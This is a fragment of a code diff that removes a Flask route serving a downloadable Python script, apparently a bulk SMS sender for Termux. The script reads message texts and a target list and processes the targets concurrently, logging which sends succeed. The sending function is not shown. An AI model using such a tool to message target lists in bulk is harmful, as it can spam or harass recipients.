-        print("حط ملف texts.txt فيه الرسائل (سطر لكل رسالة)"); return
-    texts = load_lines(TEXTS_FILE)
-    if not texts:
-        print("ملف texts.txt فارغ"); return
-    all_t=load_lines(TARGETS_FILE)
-    done=load_checked()
-    rem=[t for t in all_t if normalize(t) not in done]
-    print(f"إجمالي: {{len(all_t)}} | تم: {{len(done)}} | متبقي: {{len(rem)}} | نصوص: {{len(texts)}}")
-    if not rem: print("ما في شيء"); return
-    succ=0
-    with ThreadPoolExecutor(max_workers=WORKERS) as ex:
-        futs=[ex.submit(process,t,texts) for t in rem]
-        for fut in as_completed(futs):
-            t,ok,msg=fut.result()
-            append(CHECKED_FILE, t)
-            if ok:
-                succ+=1
-                append(SUCCESS_FILE, f"{{t}} | {{msg}}")
-                print(f"[+] {{t}} | {{msg}}")
-            else:
-                print(f"[-] {{t}} | {{msg}}")
-    print(f"\\nانتهى | ناجح: {{succ}}")
-
-if __name__=="__main__":
-    main()
-'''
-    return Response(
-        script, mimetype="text/x-python",
-        headers={"Content-Disposition": f"attachment;filename=sms_sender_termux_slot{slot}.py"}
     )
 
 if __name__ == "__main__":
